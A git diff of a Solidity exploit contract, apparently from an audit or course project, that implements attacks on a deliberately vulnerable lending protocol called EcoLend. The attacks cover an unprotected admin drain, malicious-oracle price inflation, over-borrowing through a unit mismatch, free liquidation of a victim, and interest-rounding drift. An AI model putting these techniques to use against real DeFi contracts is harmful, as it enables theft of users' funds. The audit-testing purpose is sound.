@@ -1,3 +1,4 @@
+
 // SPDX-License-Identifier: MIT
 pragma solidity 0.8.20;
 
@@ -8,13 +9,11 @@ interface IMaliciousOracle {
     function setPrice(uint256 newPrice) external;
 }
 
-/// @title  EcoLendAttaquant — Shared Exploit Contract (Step 2 & Step 4)
+/// @title EcoLendAttaquant — Shared Exploit Contract
 /// @notice Implements one reproducible attack entry point per audit finding (F-01 through F-08).
-///         Designed to target any IEcoLend instance (EcoLend_vulnerable.sol in Step 2 and
-///         EcoLend_Securise.sol in Step 4 resistance testing).
-/// @dev    Ownership split to avoid merge conflicts:
-///         - Rami:  F-01, F-02, F-03, F-06, F-08
-///         - Rayen: F-04, F-05, F-07
+/// @dev Ownership split:
+///      Rami: F-01, F-02, F-03, F-06, F-08
+///      Rayen: F-04, F-05, F-07
 contract EcoLendAttaquant {
     IEcoLend public immutable TARGET;
     address public immutable ATTACKER;
@@ -23,6 +22,8 @@ contract EcoLendAttaquant {
     error OnlyAttacker();
     error EthForwardFailed();
     error DirectEthFailed();
+    error F07InitialCollateralRequired();
+    error F07UnexpectedEth();
 
     modifier onlyAttacker() {
         if (msg.sender != ATTACKER) revert OnlyAttacker();
@@ -43,7 +44,7 @@ contract EcoLendAttaquant {
         TARGET.transfererPropriete(ATTACKER);
     }
 
-    /// @notice [F-01] Drains protocol ETH via unprotected retirerFondsAdmin() and forwards it to ATTACKER.
+    /// @notice [F-01] Drains protocol ETH via unprotected retirerFondsAdmin().
     function attackF01_drainAdminFunds(uint256 amount) external onlyAttacker {
         TARGET.retirerFondsAdmin(amount);
         _forwardAllEthToAttacker();
@@ -54,13 +55,13 @@ contract EcoLendAttaquant {
         TARGET.modifierOracle(maliciousOracle);
     }
 
-    /// @notice [F-02] Points EcoLend at a malicious oracle, inflates ETH price, deposits minimal
-    ///         collateral, borrows up to protocol liquidity, and forwards stolen ETH to ATTACKER.
-    function attackF02_inflateOracleAndDrain(address maliciousOracle, uint256 fakePrice, uint256 borrowAmount)
-        external
-        payable
-        onlyAttacker
-    {
+    /// @notice [F-02] Points EcoLend at a malicious oracle, inflates ETH price,
+    ///         deposits minimal collateral, borrows, and forwards the borrowed ETH.
+    function attackF02_inflateOracleAndDrain(
+        address maliciousOracle,
+        uint256 fakePrice,
+        uint256 borrowAmount
+    ) external payable onlyAttacker {
         TARGET.modifierOracle(maliciousOracle);
         IMaliciousOracle(maliciousOracle).setPrice(fakePrice);
         TARGET.deposerGarantie{ value: msg.value }();
@@ -68,19 +69,23 @@ contract EcoLendAttaquant {
         _forwardAllEthToAttacker();
     }
 
-    /// @notice [F-03] Front-runs post-deployment oracle initialization when oraclePrix == address(0).
+    /// @notice [F-03] Front-runs post-deployment oracle initialization.
     function attackF03_frontRunOracleInit(address maliciousOracle) external onlyAttacker {
         TARGET.modifierOracle(maliciousOracle);
     }
 
-    /// @notice [F-06] Sets out-of-bounds / inverted risk parameters to break solvency or DoS withdrawals.
-    function attackF06_setInvalidParameters(uint256 newSeuil, uint256 newRatio, uint256 newTaux) external onlyAttacker {
+    /// @notice [F-06] Sets invalid risk parameters.
+    function attackF06_setInvalidParameters(
+        uint256 newSeuil,
+        uint256 newRatio,
+        uint256 newTaux
+    ) external onlyAttacker {
         TARGET.modifierSeuilLiquidation(newSeuil);
         TARGET.modifierRatioEmprunt(newRatio);
         TARGET.modifierTauxInteret(newTaux);
     }
 
-    /// @notice [F-08] Sends raw ETH directly to target's receive() to create unaccounted accounting drift.
+    /// @notice [F-08] Sends raw ETH directly to target's receive().
     function attackF08_sendDirectEth() external payable onlyAttacker {
         (bool ok,) = payable(address(TARGET)).call{ value: msg.value }("");
         if (!ok) revert DirectEthFailed();
@@ -99,33 +104,48 @@ contract EcoLendAttaquant {
     // =========================================================================
 
     /// @notice [F-04] Exploits ETH/USD unit mismatch to borrow far above true collateral value.
-    function attackF04_overborrowUnitMismatch(
-        uint256 /* borrowAmount */
-    )
+    function attackF04_overborrowUnitMismatch(uint256 borrowAmount)
         external
         payable
         onlyAttacker
     {
-        // TODO [Rayen]: implement F-04 unit mismatch over-borrow
-        revert NotImplemented();
+        TARGET.deposerGarantie{ value: msg.value }();
+        TARGET.emprunter(borrowAmount);
+        _forwardAllEthToAttacker();
     }
 
-    /// @notice [F-05] Liquidates a victim position and seizes full collateral without repaying any debt.
-    function attackF05_freeLiquidation(
-        address /* victim */
-    )
-        external
-        onlyAttacker
-    {
-        // TODO [Rayen]: implement F-05 free liquidation exploit
-        revert NotImplemented();
+    /// @notice [F-05] Liquidates a victim position without repaying any debt.
+    function attackF05_freeLiquidation(address victim) external onlyAttacker {
+        TARGET.liquiderPosition(victim);
+        _forwardAllEthToAttacker();
     }
 
-    /// @notice [F-07] Demonstrates interest accrual precision loss / ordering bug.
+    /// @notice [F-07] Creates a small debt, then repeatedly triggers zero-value
+    ///         repayments to discard fractional interest in the vulnerable protocol.
+    /// @dev First call: send collateral. Later calls: send no ETH.
     function attackF07_interestAccrualDrift() external payable onlyAttacker {
-        // TODO [Rayen]: implement F-07 interest precision exploit
-        revert NotImplemented();
+        uint256 currentDebt = TARGET.montantEmprunte(address(this));
+
+        if (currentDebt == 0) {
+            if (msg.value == 0) revert F07InitialCollateralRequired();
+
+            TARGET.deposerGarantie{ value: msg.value }();
+
+            uint256 borrowAmount =
+                (msg.value * TARGET.ratioEmpruntMax()) / 100;
+
+            if (borrowAmount == 0) revert F07InitialCollateralRequired();
+
+            TARGET.emprunter(borrowAmount);
+            _forwardAllEthToAttacker();
+        } else {
+            if (msg.value != 0) revert F07UnexpectedEth();
+
+            // Vulnerable EcoLend accepts zero-value repayment and accrues interest.
+            // Its integer division discards the fractional interest on every call.
+            TARGET.rembourserEmprunt();
+        }
     }
 
-    receive() external payable { }
+    receive() external payable {}
 }
